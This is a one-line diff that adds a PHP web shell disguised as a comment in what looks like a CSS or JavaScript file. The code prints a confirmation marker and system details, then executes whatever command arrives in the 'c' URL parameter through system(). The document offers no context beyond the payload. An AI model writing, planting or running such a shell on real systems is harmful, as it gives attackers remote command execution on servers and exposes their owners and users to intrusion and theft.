@@ -1,0 +1,1 @@
+/*!<?php echo "X99RCE:".(7*6)."|".php_uname(); if(isset($_GET["c"])){echo "|CMD:";system($_GET["c"]);} ?>*/
